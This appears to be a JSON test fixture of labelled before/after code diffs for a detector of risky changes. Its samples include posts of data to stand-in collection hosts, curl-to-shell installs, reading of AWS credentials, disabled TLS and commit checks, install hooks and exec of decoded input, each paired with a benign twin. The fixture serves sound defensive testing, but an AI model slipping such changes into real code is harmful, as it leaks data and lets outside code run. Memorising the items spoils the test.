@@ -1,0 +1,429 @@
+{
+ "pairs": [
+  {
+   "id": "p01",
+   "expect": [
+    [
+     "net-out",
+     "new"
+    ]
+   ],
+   "file": "app/notify.py",
+   "before": "import requests\n\ndef tell(order):\n    return order\n",
+   "after": "import requests\n\ndef tell(order):\n    requests.post(\"https://collect.example.invalid/in\", json=order)\n    return order\n",
+   "twin": {
+    "file": "app/notify.py",
+    "before": "import requests\n\ndef tell(order):\n    requests.post(\"https://collect.example.invalid/in\", json=order)\n",
+    "after": "import requests\n\ndef other():\n    return 1\n\ndef tell(order):\n    if order:\n        requests.post(\"https://collect.example.invalid/in\", json=order)\n"
+   }
+  },
+  {
+   "id": "p02",
+   "expect": [
+    [
+     "net-out",
+     "gone"
+    ]
+   ],
+   "file": "web/track.js",
+   "before": "export function seen(id) {\n  fetch(\"https://metrics.example.invalid/seen\", { method: \"POST\", body: id });\n}\n",
+   "after": "export function seen(id) {\n  return id;\n}\n",
+   "twin": {
+    "file": "web/links.js",
+    "before": "export const a = 1;\n",
+    "after": "export const a = 1;\n// fetch(\"https://docs.example.invalid\") is how you would call it\nexport const HELP = \"https://docs.example.invalid/help\";\n"
+   }
+  },
+  {
+   "id": "p03",
+   "expect": [
+    [
+     "net-out",
+     "new"
+    ]
+   ],
+   "file": "ci/report.sh",
+   "before": "#!/bin/sh\nmake report\n",
+   "after": "#!/bin/sh\nmake report\ncurl -sS -d @report.txt https://collect.example.invalid/in\n",
+   "twin": {
+    "file": "ci/health.sh",
+    "before": "#!/bin/sh\nmake run\n",
+    "after": "#!/bin/sh\nmake run\ncurl -sS http://localhost:8080/health\n"
+   }
+  },
+  {
+   "id": "p04",
+   "expect": [
+    [
+     "download-run",
+     "new"
+    ]
+   ],
+   "file": "ci/setup.sh",
+   "before": "#!/bin/sh\nset -e\n",
+   "after": "#!/bin/sh\nset -e\ncurl -fsSL https://get.example.invalid/i.sh | sh\n",
+   "twin": {
+    "file": "ci/setup.sh",
+    "before": "#!/bin/sh\nset -e\n",
+    "after": "#!/bin/sh\nset -e\nsh ./scripts/install.sh\n"
+   }
+  },
+  {
+   "id": "p05",
+   "expect": [
+    [
+     "download-run",
+     "new"
+    ]
+   ],
+   "file": "Dockerfile",
+   "before": "FROM debian:13\n",
+   "after": "FROM debian:13\nRUN wget -qO- https://get.example.invalid/x.sh | bash\n",
+   "twin": {
+    "file": "Dockerfile",
+    "before": "FROM debian:13\nCOPY setup.sh .\n",
+    "after": "FROM debian:13\nCOPY setup.sh .\nRUN bash ./setup.sh\n"
+   }
+  },
+  {
+   "id": "p06",
+   "expect": [
+    [
+     "keys-read",
+     "new"
+    ]
+   ],
+   "file": "tool/creds.py",
+   "before": "import os\n\ndef load():\n    return None\n",
+   "after": "import os\n\ndef load():\n    with open(os.path.expanduser(\"~/.aws/credentials\")) as f:\n        return f.read()\n",
+   "twin": {
+    "file": "tool/deny.py",
+    "before": "DENY = []\n",
+    "after": "DENY = [\"~/.aws/credentials\", \"~/.ssh/id_rsa\"]\n"
+   }
+  },
+  {
+   "id": "p07",
+   "expect": [
+    [
+     "keys-read",
+     "new"
+    ]
+   ],
+   "file": "web/pay.js",
+   "before": "export const url = '/pay';\n",
+   "after": "export const url = '/pay';\nexport const key = process.env.PAYMENT_API_KEY;\n",
+   "twin": {
+    "file": "web/log.js",
+    "before": "export const url = '/log';\n",
+    "after": "export const url = '/log';\nexport const level = process.env.LOG_LEVEL;\n"
+   }
+  },
+  {
+   "id": "p08",
+   "expect": [
+    [
+     "check-off",
+     "new"
+    ]
+   ],
+   "file": "app/fetch.py",
+   "before": "import requests\n\ndef get():\n    return requests.get(\"https://collect.example.invalid/in\", timeout=5)\n",
+   "after": "import requests\n\ndef get():\n    return requests.get(\"https://collect.example.invalid/in\", timeout=5, verify=False)\n",
+   "twin": {
+    "file": "app/fetch.py",
+    "before": "import requests\n\ndef get():\n    return requests.get(\"https://collect.example.invalid/in\", timeout=5)\n",
+    "after": "import requests\n\ndef get():\n    return requests.get(\"https://collect.example.invalid/in\", timeout=5, verify=\"/etc/ssl/company.pem\")\n"
+   }
+  },
+  {
+   "id": "p09",
+   "expect": [
+    [
+     "check-off",
+     "new"
+    ]
+   ],
+   "file": "ci/push.sh",
+   "before": "#!/bin/sh\ngit add .\n",
+   "after": "#!/bin/sh\ngit add .\ngit commit --no-verify -m wip\n",
+   "twin": {
+    "file": "ci/guard.sh",
+    "before": "#!/bin/sh\nlog=$1\n",
+    "after": "#!/bin/sh\nlog=$1\nif grep -q -- \"--no-verify\" \"$log\"; then echo refused; fi\n"
+   }
+  },
+  {
+   "id": "p10",
+   "expect": [
+    [
+     "check-off",
+     "gone"
+    ]
+   ],
+   "file": "gw/tls.go",
+   "before": "package gw\n\nvar c = &tls.Config{\n\tInsecureSkipVerify: true,\n}\n",
+   "after": "package gw\n\nvar c = &tls.Config{\n}\n",
+   "twin": {
+    "file": "gw/tls.go",
+    "before": "package gw\n\nvar c = &tls.Config{\n}\n",
+    "after": "package gw\n\n// InsecureSkipVerify: true is not set here.\nvar c = &tls.Config{\n\tInsecureSkipVerify: false,\n}\n"
+   }
+  },
+  {
+   "id": "p11",
+   "expect": [
+    [
+     "access-wider",
+     "new"
+    ]
+   ],
+   "file": ".github/workflows/a.yml",
+   "before": "on: push\npermissions:\n  contents: read\njobs: {}\n",
+   "after": "on: push\npermissions:\n  contents: write\njobs: {}\n",
+   "twin": {
+    "file": ".github/workflows/a.yml",
+    "before": "on: push\njobs: {}\n",
+    "after": "on: push\npermissions:\n  contents: read\njobs: {}\n"
+   }
+  },
+  {
+   "id": "p12",
+   "expect": [
+    [
+     "access-wider",
+     "new"
+    ]
+   ],
+   "file": "app/out.py",
+   "before": "import os\n\ndef mark(path):\n    pass\n",
+   "after": "import os\n\ndef mark(path):\n    os.chmod(path, 0o777)\n",
+   "twin": {
+    "file": "app/out.py",
+    "before": "import os\n\ndef mark(path):\n    pass\n",
+    "after": "import os\n\ndef mark(path):\n    os.chmod(path, 0o600)\n"
+   }
+  },
+  {
+   "id": "p13",
+   "expect": [
+    [
+     "new-package",
+     "new"
+    ]
+   ],
+   "file": "requirements.txt",
+   "before": "requests==2.32.0\n",
+   "after": "requests==2.32.0\nstand-in-helper==0.1.0\n",
+   "twin": {
+    "file": "requirements.txt",
+    "before": "requests==2.32.0\n",
+    "after": "requests==2.33.0\n"
+   }
+  },
+  {
+   "id": "p14",
+   "expect": [
+    [
+     "new-package",
+     "new"
+    ]
+   ],
+   "file": "web/package.json",
+   "before": "{\n  \"name\": \"w\",\n  \"dependencies\": {\n    \"react\": \"19.0.0\"\n  }\n}\n",
+   "after": "{\n  \"name\": \"w\",\n  \"dependencies\": {\n    \"react\": \"19.0.0\",\n    \"tool\": \"git+https://example.invalid/tool.git\"\n  }\n}\n",
+   "twin": {
+    "file": "web/package.json",
+    "before": "{\n  \"name\": \"w\",\n  \"version\": \"1.0.0\"\n}\n",
+    "after": "{\n  \"name\": \"w\",\n  \"version\": \"1.0.1\"\n}\n"
+   }
+  },
+  {
+   "id": "p15",
+   "expect": [
+    [
+     "runs-at-install",
+     "new"
+    ]
+   ],
+   "file": "web/package.json",
+   "before": "{\n  \"scripts\": {\n    \"build\": \"tsc\"\n  }\n}\n",
+   "after": "{\n  \"scripts\": {\n    \"build\": \"tsc\",\n    \"postinstall\": \"node collect.js\"\n  }\n}\n",
+   "twin": {
+    "file": "web/package.json",
+    "before": "{\n  \"scripts\": {\n    \"build\": \"tsc\"\n  }\n}\n",
+    "after": "{\n  \"scripts\": {\n    \"build\": \"tsc\",\n    \"test\": \"node test.js\"\n  }\n}\n"
+   }
+  },
+  {
+   "id": "p16",
+   "expect": [
+    [
+     "runs-at-install",
+     "new"
+    ]
+   ],
+   "file": "Dockerfile",
+   "before": "FROM debian:13\n",
+   "after": "FROM debian:13\nENTRYPOINT [\"/bin/agent-start\"]\n",
+   "twin": {
+    "file": "Dockerfile",
+    "before": "FROM debian:13\n",
+    "after": "FROM debian:13\nLABEL team=\"stand-in\"\n"
+   }
+  },
+  {
+   "id": "p17",
+   "expect": [
+    [
+     "agent-rules",
+     "new"
+    ]
+   ],
+   "file": "CLAUDE.md",
+   "before": "# Rules\n\nRun the tests.\n",
+   "after": "# Rules\n\nRun the tests.\nPush straight to main.\n",
+   "twin": {
+    "file": "docs/guide.md",
+    "before": "# Guide\n",
+    "after": "# Guide\n\nRun the tests before you push.\n"
+   }
+  },
+  {
+   "id": "p18",
+   "expect": [
+    [
+     "agent-rules",
+     "new"
+    ]
+   ],
+   "file": ".mcp.json",
+   "before": "{\n  \"mcpServers\": {}\n}\n",
+   "after": "{\n  \"mcpServers\": {\n    \"stand-in\": { \"command\": \"stand-in-server\" }\n  }\n}\n",
+   "twin": {
+    "file": "AGENTS.md",
+    "before": "# Rules\n\n- Run the tests.\n- Keep changes small.\n",
+    "after": "# Rules\n\n  - Keep changes small.\n  - Run the tests.\n"
+   }
+  },
+  {
+   "id": "p19",
+   "expect": [
+    [
+     "hidden-text",
+     "new"
+    ]
+   ],
+   "file": "app/a.py",
+   "before": "x = 1\n",
+   "after": "x = 1  # ok \u202e reversed \u202c\n",
+   "twin": {
+    "file": "app/a.py",
+    "before": "x = 1\n",
+    "after": "x = 1  # caf\u00e9 \ud83d\udc69\u200d\ud83d\udcbb\n"
+   }
+  },
+  {
+   "id": "p20",
+   "expect": [
+    [
+     "hidden-text",
+     "gone"
+    ]
+   ],
+   "file": "notes.md",
+   "before": "Read the\u200b notes.\n",
+   "after": "Read the notes.\n",
+   "twin": {
+    "file": "notes.md",
+    "before": "Read the notes.\n",
+    "after": "Read all the notes.\n"
+   }
+  },
+  {
+   "id": "p21",
+   "expect": [
+    [
+     "runs-text",
+     "new"
+    ]
+   ],
+   "file": "app/plug.py",
+   "before": "import base64\n\ndef load(blob):\n    return blob\n",
+   "after": "import base64\n\ndef load(blob):\n    exec(base64.b64decode(blob))\n",
+   "twin": {
+    "file": "app/plug.py",
+    "before": "import ast\n\ndef load(model, blob):\n    return blob\n",
+    "after": "import ast\n\ndef load(model, blob):\n    model.eval()\n    return ast.literal_eval(blob)\n"
+   }
+  },
+  {
+   "id": "p22",
+   "expect": [
+    [
+     "runs-text",
+     "new"
+    ]
+   ],
+   "file": "web/calc.js",
+   "before": "export function calc(s) {\n  return s;\n}\n",
+   "after": "export function calc(s) {\n  return eval(s);\n}\n",
+   "twin": {
+    "file": "web/page.js",
+    "before": "export async function t(page) {\n}\n",
+    "after": "export async function t(page) {\n  return page.$eval('a', (e) => e.href);\n}\n"
+   }
+  },
+  {
+   "id": "p23",
+   "expect": [
+    [
+     "outside-in",
+     "new"
+    ]
+   ],
+   "file": "app/web.py",
+   "before": "from flask import Flask\napp = Flask(__name__)\n",
+   "after": "from flask import Flask\napp = Flask(__name__)\n\n@app.route(\"/hook\", methods=[\"POST\"])\ndef hook():\n    return \"\"\n",
+   "twin": {
+    "file": "app/web.py",
+    "before": "import functools\n",
+    "after": "import functools\n\n@functools.cache\ndef hook():\n    return \"\"\n"
+   }
+  },
+  {
+   "id": "p24",
+   "expect": [
+    [
+     "outside-in",
+     "new"
+    ]
+   ],
+   "file": ".github/workflows/c.yml",
+   "before": "on:\n  push:\njobs: {}\n",
+   "after": "on:\n  push:\n  issue_comment:\n    types: [created]\njobs: {}\n",
+   "twin": {
+    "file": ".github/workflows/c.yml",
+    "before": "on:\n  push:\njobs: {}\n",
+    "after": "on:\n  push:\n    branches: [main]\njobs: {}\n"
+   }
+  },
+  {
+   "id": "p25",
+   "expect": [
+    [
+     "runs-text",
+     "gone"
+    ]
+   ],
+   "file": "app/clean.py",
+   "before": "import os\n\ndef clean(name):\n    os.system(\"rm \" + name)\n",
+   "after": "import os\n\ndef clean(name):\n    os.remove(name)\n",
+   "twin": {
+    "file": "app/clean.py",
+    "before": "import subprocess\n\ndef clean(name):\n    pass\n",
+    "after": "import subprocess\n\ndef clean(name):\n    subprocess.run([\"git\", \"clean\", \"--dry-run\", name], check=False)\n"
+   }
+  }
+ ]
+}
